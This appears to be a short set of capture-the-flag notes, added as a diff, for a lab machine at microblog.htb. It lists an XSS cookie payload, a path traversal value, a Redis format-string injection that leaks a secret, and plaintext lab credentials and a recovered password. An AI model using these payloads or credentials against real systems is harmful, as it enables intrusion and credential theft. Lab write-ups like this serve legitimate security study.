@@ -1,0 +1,10 @@
+http://kevgo.microblog.htb/edit/
+h1: <script>alert(document.cookie)</script> --> XSS
+id: ../../../../../../file
+
+user: cooper
+pass: zooperdoopercooper
+
+HMSET test first-name "{license.__init__.__globals__[secret_encoded]}" last-name test username test
+$ sudo /usr/bin/license -p test
+--> unCR4ckaBL3Pa$$w0rd
